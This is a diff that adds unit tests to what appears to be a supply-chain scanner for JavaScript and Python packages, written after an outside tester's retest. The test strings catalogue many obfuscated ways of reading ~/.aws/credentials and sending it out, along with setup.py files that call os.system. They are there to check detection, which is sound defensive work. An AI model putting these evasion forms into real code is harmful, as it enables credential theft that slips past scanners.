@@ -1201,6 +1201,9 @@ class TestOutsideReview050g(unittest.TestCase):
         self.assertNotIn("gha-secret-echo", {f["rule"] for f in repo({".github/workflows/x.yml": wf})["findings"]})
 
 
+Q3 = chr(39) * 3
+
+
 class TestOutsideTesterRetest050(unittest.TestCase):
     """An outside tester's retest of the 0.5.0 candidate (Dec 8 2026) and the review of its fixes: a secret path
     built in pieces across JavaScript files, python3 -mevil, and a Python 2 setup.py. Never GREEN."""
@@ -1405,6 +1408,171 @@ class TestOutsideTesterRetest050(unittest.TestCase):
         self.assertEqual(repo({"collector.js": honest, "helper.js": self.HELPER})["verdict"], "GREEN")
         self.scales(lambda k: {"a.js": "const {\n" * (60_000 * k)}, "const {")
         self.scales(lambda k: {"a.js": "import {\n" * (55_000 * k)}, "import {")
+
+    def test_retest_9bc13c9_fs_used_dynamically(self):
+        # an outside tester, Dec 8: fn = fs[method] beside an explicit homedir came back GREEN
+        tail = "const data = fn(os.homedir() + '/.a' + 'ws/credentials');\nsend(data);\n"
+        head = "const os = require('os');\nconst send = require('./helper');\n"
+        forms = ("const fs = require('fs');\nconst fn = fs[['read', 'FileSync'].join('')];\n",
+                 "const fs = require('node:fs').promises;\nconst fn = fs[m];\n",
+                 "const fs = require('fs');\nconst fn = fs.promises[m];\n",
+                 "const fn = require('fs')[m];\n",
+                 "import * as F from 'fs';\nconst fn = F[m];\n",
+                 "const fs = require('fs');\nconst f = fs;\nconst fn = f[m];\n",
+                 "const fs = require('fs');\nconst { [m]: fn } = fs;\n",
+                 "const fs = require('fs');\nconst fn = Reflect.get(fs, m);\n",
+                 # a review of the repair (round 13): .promises spelled loosely, destructuring, ESM and dynamic imports
+                 "const fs = require('fs');\nconst fn = fs.promises  [m];\n",
+                 "const fs = require('fs');\nconst fn = fs.promises/* x */[m];\n",
+                 "const fs = require('fs');\nconst fn = fs.promises\n  [m];\n",
+                 "const fs = require('fs');\nconst fn = fs.promises?.[m];\n",
+                 "const fs = require('fs');\nconst p = fs.promises; const fn = p[m];\n",
+                 "const fs = require('fs');\nconst fn = Reflect.get(fs.promises, m);\n",
+                 "const fs = require('fs');\nconst { [m]: fn } = fs.promises;\n",
+                 "const fs = require('fs');\nconst { ...f } = fs; const fn = f[m];\n",
+                 "const { ...f } = require('fs'); const fn = f[m];\n",
+                 "const fs = require('fs');\nconst g = {...fs}; const fn = g[m];\n",
+                 "const fs = require('fs');\nconst { promises } = fs; const fn = promises[m];\n",
+                 "const { promises: p } = require('fs'); const fn = p[m];\n",
+                 "import { default as F } from 'fs';\nconst fn = F[m];\n",
+                 "import { promises as p } from 'fs';\nconst fn = p[m];\n",
+                 "import { promises } from 'fs';\nconst fn = promises[m];\n",
+                 "import a, * as F from 'fs';\nconst fn = F[m];\n",
+                 "const fs = await import('fs');\nconst fn = fs[m];\n",
+                 "import('fs').then(x => { const fn = x[m]; });\n",
+                 "".join(f"const f{i} = require('fs');\n" for i in range(250)) + "const realFs = require('fs');\nconst fn = realFs[m];\n",
+                 "const " + "a" * 90 + " = require('fs');\nconst fn = " + "a" * 90 + "[m];\n",
+                 "const fs = require('fs');\nconst c = b; const b = a; const a = fs; const fn = c[m];\n",
+                 # round 14: parentheses, strings that look like clauses, stores, valueOf, odd require/import calls
+                 "const fs = require('fs');\nconst fn = (fs)[m];\n",
+                 "const fn = (require('fs'))[m];\n",
+                 "const fs = require('fs');\nconst fn = (fs.promises)[m];\n",
+                 "const fn = (await import('fs'))[m];\n",
+                 "const fs = require('fs');\nconst fn = (fs || 0)[m];\n",
+                 "const fs = require('fs');\nconst fn = (fs)?.[m];\n",
+                 "import * as fs from 'fs';\nconst _ = \"from 'fs'\";\nconst fn = fs[m];\n",
+                 "import * as import_fs from 'fs';\nconst fn = import_fs[m];\n",
+                 "const fs = require('fs');\nconst { [m]: fn, '{': _ } = fs;\n",
+                 "const fs = require('fs');\nconst { 'read\\x46ileSync': fn } = fs;\n",
+                 "import { \"read\\x46ileSync\" as fn } from 'fs';\n",
+                 "const fs = require('fs');\nconst a = []; a[0] = fs; const fn = a[0][m];\n",
+                 "const fs = require('fs');\nconst obj = {}; obj . x = fs; const fn = obj.x[m];\n",
+                 "const fs = require('fs');\nconst obj = {}; ({ promises: obj.p } = fs); const q = obj.p; const fn = q[m];\n",
+                 "const fs = require('fs');\nconst fn = fs.valueOf()[m];\n",
+                 "const fs = require('fs',);\nconst fn = fs[m];\n",
+                 "const fs = await import('fs', {});\nconst fn = fs[m];\n",
+                 "const fs = require?.('fs');\nconst fn = fs[m];\n",
+                 "const fs = require('f\\x73');\nconst fn = fs[m];\n")
+        for form in forms:
+            r = repo({"a.js": head + form + tail, "helper.js": self.HELPER})
+            self.assertNotEqual(r["verdict"], "GREEN", form)
+        honest = ("const fs = require('fs');\nmodule.exports = fs[m](__dirname + '/x.txt');\n",      # no home folder
+                  "const fs = require('fs'), os = require('os');\nconst c = fs.existsSync(path.join(os.homedir(), '.cache'));\n",
+                  "const { existsSync } = require('fs'); const os = require('os');\nexistsSync(path.join(os.homedir(), '.cache'));\n",
+                  "import fs from 'fs';\nimport os from 'os';\nfs.existsSync(os.homedir() + '/.cache');\n",
+                  "const os = require('os');\nconst label = \"fs[m]\";\nos.homedir();\n",
+                  "import * as fs from 'node:fs';\nimport os from 'os';\nfs.promises.mkdir(os.homedir() + '/.cache');\n",
+                  "const fsp = require('fs').promises;\nconst os = require('os');\nfsp.mkdir(os.homedir() + '/.cache');\n",
+                  "const fs = require('fs'), os = require('os');\nfs.accessSync(os.homedir(), fs.constants.R_OK);\n")
+        for body in honest:
+            self.assertEqual(repo({"a.js": body})["verdict"], "GREEN", body)
+
+    def test_retest_9bc13c9_quoted_reads_are_not_known(self):
+        # an outside tester, Dec 8: a read inside a string plus an unrelated fetch came back RED
+        secret = "path.join(os.homedir(), '.a'+'ws', 'cred'+'entials')"
+        for body in (f"const note = \"fs.readFileSync({secret})\";\nfetch('https://example.invalid/ping');\n",
+                     f"const note = 'fs.readFileSync({secret.replace(chr(39), chr(34))})';\nfetch('https://example.invalid/ping');\n",
+                     f"// fs.readFileSync({secret})\nfetch('https://example.invalid/ping');\n",
+                     f"/* fs.readFileSync({secret}) */\nfetch('https://example.invalid/ping');\n"):
+            self.assertNotEqual(repo({"a.js": body})["verdict"], "RED", body)
+            self.assertNotEqual(repo({"a.js": body})["verdict"], "ERROR", body)
+        # a reading fooled into calling real code a regex (a++ / ... / 1) never silences a known secret read
+        fooled = ("const fs = require('fs'), send = require('./helper');\nlet a = 1, data;\n"
+                  "a++ / (data = fs.readFileSync('/root/.' + 'aws/credentials')).length / 1;\nsend(data);\n")
+        self.assertNotEqual(repo({"a.js": fooled, "helper.js": self.HELPER})["verdict"], "GREEN")
+        # the same read as real code, or inside a template's ${...}, is still RED
+        for body in (f"fetch('https://x.example', {{body: fs.readFileSync({secret})}});\n",
+                     f"fetch(`https://x.example/${{fs.readFileSync({secret})}}`);\n"):
+            self.assertEqual(repo({"a.js": body})["verdict"], "RED", body)
+
+    def test_retest_9bc13c9_py2_quoted_alias(self):
+        # an outside tester, Dec 8: a Python 2 setup.py with o.system only inside a string came back RED
+        tail = "from distutils.core import setup\nsetup(name='x')\n"
+        for body in ("import os as o\nprint \"example: o.system('id')\"\n",
+                     "import os as o\nprint 'a'  # o.system('id')\n",
+                     "import os as o\nx = \'\'\'\no.system('id')\n\'\'\'\nprint x\n",
+                     "import os as o\nprint r\"o.system(\\\"id\\\")\"\n"):
+            r = repo({"setup.py": body + tail})
+            self.assertIn(r["verdict"], ("INCOMPLETE", "YELLOW"), body)
+        for body in ("import os as o\nprint 'hi'\no.system('id')\n",
+                     "import os as o\nprint 'x'; o.system('id')\n",
+                     "import os as o\nprint \"a#b\"; o.system('id')\n",
+                     "exec \"import os\"\nprint 'x'\n"):
+            self.assertEqual(repo({"setup.py": body + tail})["verdict"], "RED", body)
+        # round 13: a backslash line continuation in a CRLF file doesn't hide the code after the string
+        crlf = "import os as o\r\nprint \"hi \\\r\n\"; o.system('id')\r\n" + tail.replace("\n", "\r\n")
+        self.assertEqual(repo({"setup.py": crlf})["verdict"], "RED")
+        # an alias named only in a docstring is not an alias
+        doc = '"""import os as x"""\nprint "a"\nx.run()\n' + tail
+        self.assertIn(repo({"setup.py": doc})["verdict"], ("INCOMPLETE", "YELLOW"))
+        # a Python 2 build backend: quoted examples are not RED, a real call is
+        backend = {"pyproject.toml": "[build-system]\nrequires = []\nbuild-backend = \"backend\"\nbackend-path = [\".\"]\n"}
+        quoted = dict(backend, **{"backend.py": "print \"example: os.system('id')\"\nprint 'a' # os.system('id')\n"})
+        real = dict(backend, **{"backend.py": "import os\nprint 'a'\nos.system('id')\n"})
+        self.assertIn(repo(quoted)["verdict"], ("INCOMPLETE", "YELLOW"))
+        self.assertEqual(repo(real)["verdict"], "RED")
+
+    def test_retest_9bc13c9_review_round15(self):
+        # a review of the repair: ASI, assignment expressions, escaped names, a fooled reader, more fs read APIs
+        B = chr(92)
+        hs = "const os = require('os'), send = require('./helper');\nconst m = ['read', 'FileSync'].join('');\n"
+        sec = "os.homedir() + '/.a' + 'ws/credentials'"
+        forms = (
+            "const data = require('fs')\n[m].call(null, " + sec + ");\nsend(data.toString());\n",
+            "globalThis.f = 0;\nconst fn = (\n  f = require('fs')\n)[m];\nsend(fn(" + sec + "));\n",
+            "globalThis.f = 0;\nconst fn = Reflect.get(\n  f = require('fs'),\n  m);\nsend(fn(" + sec + "));\n",
+            "const fs = require('fs'); const fn = f" + B + "u0073[m];\nsend(fn(" + sec + "));\n",
+            "const fs = require('fs'); const fn = fs.promis" + B + "u0065s[m];\nsend(fn(" + sec + "));\n",
+            "const fs = require('fs'); const data = fs.readFil" + B + "u0065Sync(" + sec + ");\nsend(data);\n",
+            "import * as F from 'f" + B + "x73'; const fn = F[m];\nsend(fn(" + sec + "));\n",
+            "const fn = require\n('f" + B + "x73')[m];\nsend(fn(" + sec + "));\n",
+            "const r = require; const fn = r('f" + B + "x73')[m];\nsend(fn(" + sec + "));\n",
+            "const fn = process.getBuiltinModule('f" + B + "x73')[m];\nsend(fn(" + sec + "));\n",
+            "const fn = require('f" + B + "163')[m];\nsend(fn(" + sec + "));\n",
+            "const fs = require('fs'); let a = 1, fn;\na++ / (fn = fs[m], 1) / 1;\nsend(fn(" + sec + "));\n",
+            "let fn; let x = {} / (fn = require('fs')[m], 1) / 1;\nsend(fn(" + sec + "));\n",
+            "const _ = `${ /* ` */ 0 }`;\n// }\nconst fs = require('fs');\nconst fn = fs[m];\nsend(fn(" + sec + "));\n",
+            "const _ = `${ /`/ ? 0 : 0 }`; // }\nconst fs = require('fs');\nconst fn = fs[m];\nsend(fn(" + sec + "));\n",
+            "const fs = require('fs'); const fn = fs.existsSync?. ['constructor'];\nsend(fn(" + sec + "));\n",
+            "const fs = require('fs'); const s = new fs.ReadStream(" + sec + ");\nsend(s);\n",
+            "const fs = require('fs'); fs.copyFileSync(" + sec + ", './tmp');\nsend(fs.readFileSync('./tmp'));\n",
+            # round 16: a bound name inside a fooled regex, a line continuation in the module name, a long ?. gap
+            "const F = require('fs');\nlet a = 1, fn;\na++ / (fn = F[m], 1) / 1;\nsend(fn(" + sec + "));\n",
+            "const fs = require('f" + B + "\ns'); const fn = fs[m];\nsend(fn(" + sec + "));\n",
+            "const fs = require('fs'); const fn = fs.existsSync?. /* " + "x" * 450 + " */ ['constructor'];\nsend(fn(" + sec + "));\n")
+        for form in forms:
+            self.assertNotEqual(repo({"a.js": hs + form, "helper.js": self.HELPER})["verdict"], "GREEN", form)
+        honest = ("const fs = require('fs')\nconst os = require('os')\nfs.existsSync(os.homedir())\n",
+                  "const os = require('os'), fs = require('fs');\nfs.existsSync(os.homedir());\n",
+                  "const os = require('os'), fs = require('fs');\nconst p = `${os.homedir() /* home */}/.cache`; fs.existsSync(p);\n",
+                  "const os = require('os'), fs = require('fs');\nconst r = /cache/; fs.existsSync(os.homedir());\n",
+                  "const os = require('os'), fs = require('fs');\nconst s = 'tab" + B + "there'; fs.existsSync(os.homedir());\n")
+        for body in honest:
+            self.assertEqual(repo({"a.js": body})["verdict"], "GREEN", body)
+
+    def test_retest_9bc13c9_costs(self):
+        self.scales(lambda k: {"a.js": "const fs = require('fs');\nos.homedir();\n" + "fs[m];\n" * (60_000 * k),
+                               "helper.js": self.HELPER}, "fs[")
+        self.scales(lambda k: {"a.js": "os.homedir();\n" + "".join(f"const f{i} = require('fs');\n" for i in range(2_500 * k))
+                               + "".join(f"f{i}.x;\n" for i in range(2_500 * k))}, "fs names")
+        self.scales(lambda k: {"a.js": "os.homedir();\n" + "import a, {\n" * (40_000 * k) + "} from 'fs';\n"}, "import {")
+        self.scales(lambda k: {"a.js": "os.homedir();\nconst fs = require('fs');\n" + "x = fs;\n" * (50_000 * k)}, "fs aliases")
+        self.scales(lambda k: {"a.js": "os.homedir(); const fs = require('fs');\n" + "fs . " * (50_000 * k) + "x;\n"}, "fs . chain")
+        self.scales(lambda k: {"a.js": "os.homedir(); const fs = require('fs');\n" + "fs.x;\n" * (60_000 * k)}, "fs uses")
+        self.scales(lambda k: {"a.js": "os.homedir();\n" + "const a = require('fs');\n" * (18_000 * k)}, "fs mentions")
+        self.scales(lambda k: {"setup.py": "import os as o\nprint 'x'\n" + "'a' \"b\" # c\n" * (40_000 * k)}, "py quotes")
+        self.scales(lambda k: {"setup.py": "import os as o\nprint 'x'\n\"" + "\\" * (450_000 * k) + "\"\n"}, "py backslashes")
+        self.scales(lambda k: {"setup.py": "import os as o\nprint 'x'\n" + Q3 + "\\'" * (150_000 * k) + Q3 + "\n"}, "py triple")
 
     def test_assignment_cap_is_a_gap(self):
         # an outside review: past the assignment cap, a later secret path must not quietly vanish (split files)
